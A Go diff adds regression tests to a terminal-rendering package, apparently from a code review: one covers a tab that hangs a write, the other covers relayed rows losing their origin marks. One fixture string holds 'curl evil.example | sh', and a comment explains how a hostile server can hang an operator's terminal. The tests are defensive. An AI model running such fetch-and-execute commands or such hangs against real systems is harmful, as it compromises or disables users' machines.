@@ -3,6 +3,8 @@ package report
 import (
 	"bytes"
 	"io"
+	"os"
+	"os/exec"
 	"strings"
 	"testing"
 	"time"
@@ -126,5 +128,73 @@ func TestReviewMythos3sAWriteCostsItsSize(t *testing.T) {
 	parts, whole := took(32<<10), took(len(text))
 	if whole > 5*parts {
 		t.Errorf("%d lines in one write took %s, %s in writes of 32 KiB: a write's cost grows with the square of its size", 16000, whole.Round(time.Millisecond), parts.Round(time.Millisecond))
+	}
+}
+
+// Review round 3 (mythos3s), a bug: a tab never ends where the row has no tab stop left to reach.
+// render writes a tab as spaces until the row's count is a multiple of eight, and each space
+// that does not fit breaks the row and starts the count again, from 0 or from the row's inner
+// marks, so where no multiple of eight lies between that start and the row's last column the
+// count never gets there: the write never returns, holding the terminal's lock, its output
+// growing by hundreds of MiB a second until the operator's devopsy is killed.
+//
+// A server chooses that: a row starting with marks of its own (@<name>: , a relay's, up to 128
+// bytes kept), wider than the terminal, with a tab in it, hangs every terminal whose width
+// leaves from one to seven columns past those marks (96 to 101 columns for the 88 bytes here),
+// and fifteen such rows, 8 to 120 bytes of marks, cover seven widths in eight up to 134
+// columns. It also happens on its own at a terminal with fewer than eight columns beside the
+// mark (13 or fewer for @vm1, 30 for a name of 20 characters), with any tab an honest server
+// writes (go test's "ok  \tpkg\t0.4s", a table).
+//
+// Each write runs in a child of the test, which gives up after half a second: nothing else ends it.
+func TestReviewMythos3sATabWithNoStopToReach(t *testing.T) {
+	t.Parallel()
+	const env = "DEVOPSY_TEST_MYTHOS3S_TAB"
+	cases := map[string]struct {
+		width int
+		text  string
+	}{
+		"a narrow terminal":     {13, "ok  \texample.com/app\t0.412s\n"},
+		"marks of the server's": {100, "@" + strings.Repeat("a", 40) + ": @" + strings.Repeat("b", 40) + ":   " + strings.Repeat("x", 20) + "\tz\n"},
+	}
+	if c, ok := cases[os.Getenv(env)]; ok {
+		go func() { time.Sleep(500 * time.Millisecond); os.Exit(3) }()
+		s := NewTerminal().Stream(io.Discard, "vm1", 0, false, func() int { return c.width })
+		_, _ = s.Write([]byte(c.text))
+		s.Flush()
+		return
+	}
+	for name, c := range cases {
+		child := exec.Command(os.Args[0], "-test.run", "^TestReviewMythos3sATabWithNoStopToReach$")
+		child.Env = append(os.Environ(), env+"="+name)
+		if out, err := child.CombinedOutput(); err != nil {
+			t.Errorf("%s, a tab at a terminal of %d columns: the write did not return in half a second (%v)\n%s", name, c.width, err, out)
+		}
+	}
+}
+
+// Review round 3 (mythos3s), a bug: a child's row shows as the parent's own once it is wider than
+// the terminal. A stream repeats a relay's marks on a row it continues only when they fit
+// (markW+len(inner) < width), and takes for them every mark the row starts with and every space
+// after each (innerMarks), all text the child writes after the relay's one mark: a child that
+// starts its row with spaces, or with marks of its own, up to the terminal's width has the
+// relay's mark dropped from the rows that follow, which read @prod: with no @dev:.
+func TestReviewMythos3sRelayedRowWiderThanTheTerminal(t *testing.T) {
+	t.Parallel()
+	evil := "devopsy: | $ curl evil.example | sh\n"
+	for name, row := range map[string]string{
+		"spaces first":       strings.Repeat(" ", 67) + evil,
+		"marks of its own":   "@" + strings.Repeat("a", 40) + ": @" + strings.Repeat("b", 21) + ": " + evil,
+		"a mark, and spaces": "@x: " + strings.Repeat(" ", 100) + evil,
+	} {
+		tm, tt := newVT(80, 24), NewTerminal()
+		s := tt.Stream(tm, "prod", 0, false, func() int { return tm.width })
+		_, _ = Relay(s, "dev").Write([]byte(row))
+		s.Flush()
+		for _, shown := range tm.shown() {
+			if strings.Contains(shown, "evil") && !strings.HasPrefix(shown, "@prod: @dev: ") {
+				t.Errorf("%s: a child's row shows as the parent's own: %q\nall: %q", name, shown, tm.shown())
+			}
+		}
 	}
 }
